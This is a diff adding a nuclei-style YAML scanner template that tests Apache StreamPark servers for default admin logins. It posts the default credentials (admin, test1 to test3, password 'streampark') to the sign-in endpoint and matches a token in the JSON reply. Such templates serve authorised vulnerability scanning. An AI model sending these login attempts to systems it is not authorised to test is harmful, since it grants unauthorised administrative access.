@@ -1,0 +1,43 @@
+id: apache-streampark-default-login
+name: Apache Streampark - Default Login
+author: icarot
+severity: high
+description: Apache Streampark server enables default admin credentials. An attacker can execute unauthorized operations.
+tags:
+- apache
+- streampark
+- default-login
+- vuln
+- nuclei
+references:
+- https://github.com/apache/streampark
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /passport/signin HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded;charset=UTF-8
+
+
+    password={{password}}&username={{username}}&loginType=PASSWORD'
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    - test1
+    - test2
+    - test3
+    password:
+    - streampark
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(content_type, "application/json")
+    - contains_all(body, "userId\":", "username\":", "token\":", "expire\":")
